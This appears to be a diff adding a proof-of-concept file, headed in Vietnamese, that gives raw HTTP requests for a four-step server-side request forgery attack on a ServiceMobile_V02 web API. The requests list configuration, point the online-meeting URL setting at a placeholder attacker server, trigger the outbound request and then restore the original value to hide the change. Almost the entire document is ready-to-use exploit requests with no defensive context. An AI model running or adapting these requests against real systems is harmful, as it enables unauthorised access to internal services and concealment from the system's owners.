@@ -1,0 +1,35 @@
+=== BƯỚC 1: Liệt kê config, lấy systemParameterId ===
+
+GET /ServiceMobile_V02/api/manager/get-lst-param?page=0&size=100&keywordCode=ONLINE_MEETING HTTP/1.1
+Host: TARGET
+Cookie: JSESSIONID=....
+
+
+=== BƯỚC 2: Sửa URL config → trỏ về attacker server ===
+
+POST /ServiceMobile_V02/api/manager/put-param/1234 HTTP/1.1
+Host: TARGET
+Cookie: JSESSIONID=....
+Content-Type: application/json
+
+{"module":"MEETING","code":"ONLINE_MEETING_URL","name":"ONLINE_MEETING_URL","value":"http://ATTACKER_SERVER:PORT","description":"test","orgId":1}
+
+
+=== BƯỚC 3: Trigger SSRF ===
+
+POST /ServiceMobile_V02/resources/onlineMeetingAction/createOnlineMeeting
+Host: TARGET
+Cookie: JSESSIONID=....
+Content-Type: application/x-www-form-urlencoded
+
+data={"title":"test","startTime":"2026-12-30 10:00","endTime":"2026-12-30 11:00","presidentInfo":"test","prepareInfo":"test"}&isSecurity=0
+
+
+=== BƯỚC 4: Khôi phục config gốc ===
+
+POST /ServiceMobile_V02/api/manager/put-param/1234 HTTP/1.1
+Host: TARGET
+Cookie: JSESSIONID=....
+Content-Type: application/json
+
+{"module":"MEETING","code":"ONLINE_MEETING_URL","name":"ONLINE_MEETING_URL","value":"GIA_TRI_GOC","description":"...","orgId":1}
